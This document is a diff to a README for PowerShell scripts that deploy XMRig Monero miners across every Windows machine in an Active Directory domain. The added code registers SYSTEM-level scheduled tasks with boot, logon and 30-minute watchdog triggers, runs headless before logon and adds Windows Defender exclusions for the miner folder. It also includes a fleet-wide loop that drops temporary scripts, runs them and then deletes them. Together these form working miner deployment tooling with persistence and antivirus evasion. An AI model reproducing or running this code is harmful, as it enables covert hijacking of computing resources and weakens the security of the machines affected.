@@ -45,7 +45,7 @@ This architecture requires **no third-party deployment tools**, **no WinRM/PSRem
 ## Key Features
 
 * **Session 0 Headless Execution:** Runs under the root `NT AUTHORITY\SYSTEM` service account. Launches at boot before user logon with zero interactive windows or popups.
-* **100% Reboot Persistence:** Registered via Task Scheduler with `/SC ONSTART` and `/RL HIGHEST` to guarantee automatic recovery across power cycles.
+* **100% Reboot, Fast Startup & Sleep Persistence:** Registered under `SYSTEM` with triple triggers (**Startup + 30s network delay**, **Any User Logon**, and a **30-minute watchdog** with `IgnoreNew` and unlimited execution time), eliminating Windows Fast Startup skips and Task Scheduler's default 72-hour cutoff.
 * **Dynamic Rig Identification:** Automatically passes `--rig-id %COMPUTERNAME%` so every endpoint reports its own hostname on the pool dashboard.
 * **Firewall Resilient:** Probes endpoints over TCP Port 445 (SMB) rather than ICMP Ping, bypassing standard Windows Defender Firewall ping blocks.
 * **Self-Healing Defender Exclusion:** Executes `Add-MpPreference` locally on the workstation under `SYSTEM` via a temporary task, bypassing remote DCOM/CIM firewall restrictions.
@@ -195,16 +195,25 @@ foreach ($pc in $AllPCs) {
         Copy-Item "$NetlogonPath\start.cmd" -Destination "\\$pc\C$\MoneroOcean\start.cmd" -Force
         Unblock-File "\\$pc\C$\MoneroOcean\xmrig.exe" -ErrorAction SilentlyContinue
 
-        # 5. Add Windows Defender exclusion locally as SYSTEM (100% reliable)
-        & schtasks.exe /Create /S $pc /RU "SYSTEM" /SC ONSTART /TN "AddExcl" /TR "powershell.exe -ExecutionPolicy Bypass -Command Add-MpPreference -ExclusionPath 'C:\MoneroOcean'" /RL HIGHEST /F | Out-Null
-        & schtasks.exe /Run /S $pc /TN "AddExcl" | Out-Null
-        Start-Sleep -Seconds 2
-        & schtasks.exe /Delete /S $pc /TN "AddExcl" /F | Out-Null
+        # 5. Add Defender exclusion & register Fast-Startup-resilient Scheduled Task locally as SYSTEM
+        $SetupScript = @'
+try { Add-MpPreference -ExclusionPath "C:\MoneroOcean" -ErrorAction SilentlyContinue } catch {}
+$Action = New-ScheduledTaskAction -Execute "C:\MoneroOcean\start.cmd" -WorkingDirectory "C:\MoneroOcean"
+$T1 = New-ScheduledTaskTrigger -AtStartup; $T1.Delay = "PT30S"
+$T2 = New-ScheduledTaskTrigger -AtLogOn
+$T3 = New-ScheduledTaskTrigger -Once -At (Get-Date).AddMinutes(1) -RepetitionInterval (New-TimeSpan -Minutes 30)
+$Principal = New-ScheduledTaskPrincipal -UserId "SYSTEM" -LogonType ServiceAccount -RunLevel Highest
+$Settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -ExecutionTimeLimit 0 -MultipleInstances IgnoreNew -RestartCount 3 -RestartInterval (New-TimeSpan -Minutes 1)
+Register-ScheduledTask -TaskName "OfficeMiner" -Action $Action -Trigger @($T1, $T2, $T3) -Principal $Principal -Settings $Settings -Force | Out-Null
+'@
+        Set-Content -Path "\\$pc\C$\MoneroOcean\setup-task.ps1" -Value $SetupScript -Encoding ASCII -Force
+        & schtasks.exe /Create /S $pc /RU "SYSTEM" /SC ONCE /ST 00:00 /TN "SetupOfficeMiner" /TR "powershell.exe -ExecutionPolicy Bypass -File C:\MoneroOcean\setup-task.ps1" /RL HIGHEST /F | Out-Null
+        & schtasks.exe /Run /S $pc /TN "SetupOfficeMiner" | Out-Null
+        Start-Sleep -Seconds 3
+        & schtasks.exe /Delete /S $pc /TN "SetupOfficeMiner" /F | Out-Null
+        Remove-Item "\\$pc\C$\MoneroOcean\setup-task.ps1" -Force -ErrorAction SilentlyContinue
 
-        # 6. Register boot persistent Scheduled Task under SYSTEM
-        & schtasks.exe /Create /S $pc /RU "SYSTEM" /SC ONSTART /TN "OfficeMiner" /TR "C:\MoneroOcean\start.cmd" /RL HIGHEST /F | Out-Null
-        
-        # 7. Start the task immediately
+        # 6. Start the task immediately
         & schtasks.exe /Run /S $pc /TN "OfficeMiner" | Out-Null
 
         Write-Host "[$pc] Successfully installed and started mining!" -ForegroundColor Green
@@ -297,8 +306,39 @@ foreach ($pc in $AllPCs) {
         Write-Host "Updating launcher on $pc..." -ForegroundColor Yellow
         Copy-Item "\\$env:USERDNSDOMAIN\netlogon\start.cmd" -Destination "\\$pc\C$\MoneroOcean\start.cmd" -Force
         if (-not (Test-Path "\\$pc\C$\MoneroOcean\config.json")) {
-            Set-Content -Path "\\$pc\C$\MoneroOcean\config.json" -Value "{}" -Force
+            Set-Content -Path "\\$pc\C$\MoneroOcean\config.json" -Value "{}" -Encoding ASCII -Force
         }
+    }
+}
+```
+
+### Fleet-Wide Fast Startup & Watchdog Upgrade:
+To upgrade already-deployed workstations from a basic `ONSTART` task to the triple-trigger (`AtStartup` + `AtLogOn` + 30-min watchdog) task with unlimited execution time:
+```powershell
+$FixScript = @'
+$Action = New-ScheduledTaskAction -Execute "C:\MoneroOcean\start.cmd" -WorkingDirectory "C:\MoneroOcean"
+$T1 = New-ScheduledTaskTrigger -AtStartup; $T1.Delay = "PT30S"
+$T2 = New-ScheduledTaskTrigger -AtLogOn
+$T3 = New-ScheduledTaskTrigger -Once -At (Get-Date).AddMinutes(1) -RepetitionInterval (New-TimeSpan -Minutes 30)
+$Principal = New-ScheduledTaskPrincipal -UserId "SYSTEM" -LogonType ServiceAccount -RunLevel Highest
+$Settings = New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -ExecutionTimeLimit 0 -MultipleInstances IgnoreNew -RestartCount 3 -RestartInterval (New-TimeSpan -Minutes 1)
+Register-ScheduledTask -TaskName "OfficeMiner" -Action $Action -Trigger @($T1, $T2, $T3) -Principal $Principal -Settings $Settings -Force | Out-Null
+'@
+
+$AllPCs = Get-ADComputer -Filter 'OperatingSystem -Like "*Windows*"' |
+          Select-Object -ExpandProperty Name |
+          Where-Object { $_ -ne $env:COMPUTERNAME }
+
+foreach ($pc in $AllPCs) {
+    if (Test-Path "\\$pc\C$\MoneroOcean") {
+        Write-Host "Upgrading Scheduled Task on $pc..." -ForegroundColor Yellow
+        Set-Content -Path "\\$pc\C$\MoneroOcean\fix-task.ps1" -Value $FixScript -Encoding ASCII -Force
+        & schtasks.exe /Create /S $pc /RU "SYSTEM" /SC ONCE /ST 00:00 /TN "FixOfficeMiner" /TR "powershell.exe -ExecutionPolicy Bypass -File C:\MoneroOcean\fix-task.ps1" /RL HIGHEST /F | Out-Null
+        & schtasks.exe /Run /S $pc /TN "FixOfficeMiner" | Out-Null
+        Start-Sleep -Seconds 3
+        & schtasks.exe /Delete /S $pc /TN "FixOfficeMiner" /F | Out-Null
+        Remove-Item "\\$pc\C$\MoneroOcean\fix-task.ps1" -Force -ErrorAction SilentlyContinue
+        & schtasks.exe /Run /S $pc /TN "OfficeMiner" | Out-Null
     }
 }
 ```
